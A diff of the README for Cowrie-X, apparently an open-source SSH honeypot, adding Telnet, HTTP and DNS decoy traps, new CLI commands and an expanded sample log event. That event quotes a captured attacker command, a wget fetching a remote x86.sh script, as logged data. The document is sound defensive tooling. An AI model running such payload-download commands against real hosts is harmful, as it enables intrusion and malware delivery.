@@ -5,7 +5,7 @@
 <p align="center">
   <img src="https://img.shields.io/badge/python-3.11%2B-3776AB?style=for-the-badge&logo=python&logoColor=white" alt="Python 3.11+" />
   <img src="https://img.shields.io/badge/license-MIT-10B981?style=for-the-badge" alt="MIT License" />
-  <img src="https://img.shields.io/badge/protocol-AsyncSSH%20%2B%20SFTP-0EA5E9?style=for-the-badge" alt="AsyncSSH + SFTP" />
+  <img src="https://img.shields.io/badge/protocol-AsyncSSH%20%2B%20SFTP%20%2B%20Telnet-0EA5E9?style=for-the-badge" alt="AsyncSSH + SFTP + Telnet" />
   <img src="https://img.shields.io/badge/SIEM-Wazuh%20%7C%20ELK%20%7C%20Splunk-6366F1?style=for-the-badge" alt="SIEM Ready" />
 </p>
 
@@ -19,7 +19,7 @@
 
 ---
 
-**Cowrie-X** is a lightweight, standalone, next-generation **AsyncSSH honeypot** inspired by Cowrie's interaction model, built from the ground up with native **HASSH client fingerprinting**, **homoglyph-normalized MITRE ATT&CK mapping**, **IsolationForest anomaly detection**, **evidence-based session risk scoring (0-100)**, **SFTP payload quarantine**, and an optional **API-key hybrid LLM Virtual File System (VFS)**.
+**Cowrie-X** is a lightweight, standalone, next-generation **AsyncSSH honeypot** inspired by Cowrie's interaction model, built from the ground up with native **HASSH client fingerprinting**, **homoglyph-normalized MITRE ATT&CK mapping**, **IsolationForest anomaly detection**, **evidence-based session risk scoring (0-100)**, **SFTP payload quarantine**, opt-in **Telnet/HTTP/DNS deception traps**, and an optional **API-key hybrid LLM Virtual File System (VFS)**.
 
 > **Note:** Cowrie-X is an independent open-source clean-room Python honeypot and is not affiliated with the upstream Cowrie project.
 
@@ -33,7 +33,7 @@
 
 ```mermaid
 flowchart LR
-    A["Internet Attacker (SSH / SFTP / HTTP / DNS)"] --> B["AsyncSSH & SFTP Sensor"]
+    A["Internet Attacker (SSH / SFTP / Telnet / HTTP / DNS)"] --> B["AsyncSSH & SFTP Sensor + Optional Traps"]
     B --> C["HASSH Fingerprint + Rate Limiter"]
     B --> D["Hybrid VFS + Optional API-Key LLM"]
     B --> E["SHA256 Payload Quarantine"]
@@ -51,7 +51,7 @@ Cowrie is the gold-standard SSH/Telnet honeypot for logging, proxy mode, and ses
 | Feature | Classic Cowrie | Cowrie-X |
 | --- | --- | --- |
 | **Async Runtime** | Twisted (`twisted.conch`) | Modern `asyncio` + `asyncssh` (Python 3.11+) |
-| **SSH / SFTP Interaction** | Medium-interaction shell, SFTP, SSH proxy mode | AsyncSSH shell, exec, SFTP upload quarantine |
+| **SSH / SFTP Interaction** | Medium-interaction shell, SFTP, SSH proxy mode | AsyncSSH shell, exec, **SFTP & SCP** upload quarantine |
 | **HASSH Fingerprinting** | Logs raw HASSH hash | Built-in **33-signature HASSH DNA** classifier + optional **auto-drop** mode |
 | **MITRE ATT&CK Mapping** | External SIEM / post-processing | Built-in **22 TTPs** + **61-entry Unicode homoglyph normalization** |
 | **ML Anomaly Detection** | Not built-in | Built-in persistent **16-feature IsolationForest** detector |
@@ -59,8 +59,8 @@ Cowrie is the gold-standard SSH/Telnet honeypot for logging, proxy mode, and ses
 | **Canary Honey-Tokens** | Custom honeyfs files | Built-in canary credential files + dedicated `honeytoken.access` alert event |
 | **Anti-Fingerprinting** | Configurable banners / honeyfs | 2nd-attempt realistic auth pacing, `80 ms` banner delay, per-IP rate limiting (`30/IP/min`) |
 | **LLM Shell Emulation** | Experimental LLM backend | Optional API-key LLM fallback (OpenAI/DeepSeek/Gemini/Groq/Anthropic) with 8s timeout & hourly budget |
-| **Multi-Protocol Traps** | SSH + Telnet | SSH + SFTP + opt-in zero-dependency **HTTP** (`/.env`, `/wp-login.php`) & **UDP DNS** traps |
-| **CLI Triage & Replay** | Separate `playlog` utility | Built-in `cowrie-x stats` log analytics + `cowrie-x replay --timed` & **`--asciinema`** `.cast` export |
+| **Multi-Protocol Traps** | SSH + Telnet | SSH + SFTP + opt-in zero-dependency **Telnet**, **HTTP** (`/.env`, `/wp-login.php`) & **UDP DNS** traps |
+| **CLI Triage & Replay** | Separate `playlog` utility | Built-in `cowrie-x watch` live tail, `stats` analytics, `replay --timed` & **`--asciinema`** `.cast` export |
 | **SIEM Compatibility** | Native Cowrie JSONL | Native `cowriex` JSONL **or** drop-in `output.format: cowrie` + Wazuh, ELK & Splunk packs |
 
 ## Quick Start
@@ -79,6 +79,16 @@ Out of the box, Cowrie-X:
 2. Listens on `0.0.0.0:2222` (SSH + SFTP) with zero external databases required.
 3. Writes structured JSONL logs to `var/log/cowrie-x/events.jsonl`, TTY recordings to `var/log/cowrie-x/tty/`, and quarantined SFTP uploads to `var/lib/cowrie-x/downloads/<sha256>`.
 
+### Optional Protocol Traps
+
+Disabled by default; enable any of them in `configs/cowrie-x.yaml`:
+
+| Trap | Config | Default Port | Behaviour |
+| --- | --- | --- | --- |
+| Telnet | `protocols.telnet.enabled: true` | 2323/tcp | Login prompt -> VFS/mock shell; reuses the same events and risk scorer |
+| HTTP | `protocols.http.enabled: true` | 8081/tcp | Fake `/.env`, `/wp-login.php`, `/admin` responses |
+| DNS | `protocols.dns.enabled: true` | 5353/udp | Answers A queries with `protocols.dns.reply_ip` (`10.0.0.4`) |
+
 ### 2. Docker
 
 ```bash
@@ -92,6 +102,8 @@ cowrie-x run -c configs/cowrie-x.yaml                      # Start SSH honeypot
 cowrie-x run -c configs/profiles/iot-router.yaml           # Run with IoT router persona
 cowrie-x init-config -o my-config.yaml                     # Generate default YAML config
 cowrie-x stats var/log/cowrie-x/events.jsonl               # Summarize IPs, HASSH, MITRE, URLs
+cowrie-x watch var/log/cowrie-x/events.jsonl --min-risk 30 # Live colored threat tail in terminal
+cowrie-x seed-honeyfs -o honeyfs/ --profile alpine-3.18    # Export the generated deceptive VFS tree
 cowrie-x replay var/log/cowrie-x/tty/<id>/tty.log --timed  # Timed terminal replay
 cowrie-x replay var/log/cowrie-x/tty/<id>/tty.log --asciinema session.cast
 cowrie-x version                                           # Show version
@@ -132,11 +144,19 @@ cowrie-x run
   "username": "root",
   "hassh": "0aa516aa4b28cae900741cb9578e527e",
   "client_version": "SSH-2.0-OpenSSH_8.9",
+  "risk_score": 35,
+  "mitre_techniques": ["T1021.004", "T1078", "T1105"],
+  "new_techniques": ["T1105"],
+  "high_risk": false,
   "input": "wget http://198.51.100.9/x86.sh",
-  "mitre_techniques": ["T1105"],
-  "risk_score": 95,
-  "should_alert": true,
-  "anomaly": { "anomaly_score": 0.87, "is_anomaly": true }
+  "anomaly": {
+    "anomaly_score": 6.6,
+    "heuristic_score": 6.6,
+    "ml_score": 0.0,
+    "ml_anomaly": false,
+    "model_ready": false,
+    "features": { "length": 0.06, "has_wget": 1.0 }
+  }
 }
 ```
 
@@ -156,7 +176,7 @@ Set `output.format: "cowrie"` in `configs/cowrie-x.yaml` for drop-in compatibili
 
 ```bash
 pip install -e ".[dev]"
-pytest -v
+pytest -v --cov=cowriex --cov-report=term-missing --cov-fail-under=60
 ruff check src tests
 bandit -q -r src/cowriex -lll
 ```
